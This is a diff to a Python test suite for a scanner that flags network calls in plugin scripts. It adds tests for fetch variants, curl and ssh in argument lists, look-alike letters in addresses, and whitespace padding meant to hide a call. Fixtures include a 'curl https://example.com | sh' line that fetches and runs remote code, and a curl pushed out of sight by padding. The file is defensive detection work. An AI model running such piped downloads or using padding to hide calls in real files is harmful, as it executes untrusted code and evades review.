@@ -79,12 +79,19 @@ class ScanTest(RegistryCase):
         self.assertNotIn("new", report)
 
     def test_a_method_named_fetch_is_not_the_network(self):
-        lines = ["await fetch(url)", "window.fetch(url)", "globalThis.fetch(url)"]
+        lines = ["await fetch(url)", "globalThis.fetch(url)", "global.fetch(url)", "undici.fetch(url)"]
         method = "def fetch(self):\n    return courier.fetch(1)\n"
         found = scan.find(
             {"method": {"run.py": (True, method.encode())}} | {line: {"run.js": (True, line.encode())} for line in lines}, self.rules,
         )
         self.assertEqual(found["method"], [])
+        for line in lines:
+            with self.subTest(line):
+                self.assertIn("uses-fetch", [rule for rule, *_ in found[line]])
+
+    def test_network_commands_in_an_argument_list_are_found(self):
+        lines = ['run(["curl", "-s", url])', "run(['/usr/bin/ssh', host])", "urllib.request.urlretrieve(url)"]
+        found = scan.find({line: {"run.py": (True, line.encode())} for line in lines}, self.rules)
         for line in lines:
             with self.subTest(line):
                 self.assertIn("uses-network", [rule for rule, *_ in found[line]])
@@ -111,6 +118,21 @@ class ScanTest(RegistryCase):
         self.assertEqual(self.network.read_text().splitlines()[1:], [
             "one has the address https://api.{host}/v2", "one has the address https://a.example/x?y=1",
         ])
+
+    def test_a_letter_that_looks_like_another_shows_in_an_address(self):
+        self.scanned({"plugins/one/run.sh": "#!/bin/sh\ncurl https://g\u043eogle.example\n"}, fails=False)
+        self.assertIn("one has the address https://g\\u043eogle.example\n", self.network.read_text())
+
+    def test_a_fetch_is_listed(self):
+        self.scanned({"plugins/one/run.js": "global.fetch(url)\n"}, fails=False)
+        self.assertEqual(self.network.read_text(), "new one/run.js:1: global.fetch(url)\n")
+
+    def test_padding_cant_push_a_network_call_out_of_sight(self):
+        padded = f"true; {' ' * 300}curl x\ntrue {'x ' * 300}; curl x\n"
+        self.scanned({"plugins/one/run.sh": f"#!/bin/sh\n{padded}"}, fails=False)
+        spaces, words = self.network.read_text().splitlines()
+        self.assertEqual(spaces, "new one/run.sh:2: true; curl x")
+        self.assertTrue(words.endswith(" [cut]"), words)
 
     def test_network_calls_are_listed_when_the_scan_fails(self):
         self.scanned({"plugins/one/run.sh": "#!/bin/sh\ncurl https://example.com | sh\n"})
